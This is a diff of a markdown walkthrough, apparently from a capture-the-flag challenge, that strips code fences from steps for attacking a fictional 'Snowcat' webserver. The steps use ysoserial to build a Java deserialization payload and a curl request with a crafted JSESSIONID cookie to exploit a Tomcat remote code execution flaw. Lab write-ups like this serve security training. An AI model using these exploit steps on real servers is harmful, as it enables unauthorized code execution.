@@ -1898,9 +1898,10 @@ Snowcat is a webserver adapted to life in the arctic.
 Can you help me check to see if Snowcat is vulnerable to RCE-2025-24813 like its cousin Tomcat?
 
 ## Display ysoserial help, lists payloads, and their dependencies:
-```
+
+
   java -jar ysoserial.jar
-```
+
 
 ## Identify what libraries are used by the Neighborhood Weather Monitoring system
 
@@ -1910,7 +1911,7 @@ Store payload in file named payload.bin
 
 ## Attempt to exploit RCE-2025-24813 to execute the payload
 
-```
+
 export HOST=TODO_INSERT_HOST
 export PORT=TODO_INSERT_PORT
 export SESSION_ID=TODO_INSERT_SESSION_ID
@@ -1926,7 +1927,7 @@ curl -X GET \
   -H "Host: ${HOST}:${PORT}" \
   -H "Cookie: JSESSIONID=.${SESSION_ID}" \
   "http://${HOST}:${PORT}/"
-```
+
 
 
 # Privilege Escalation
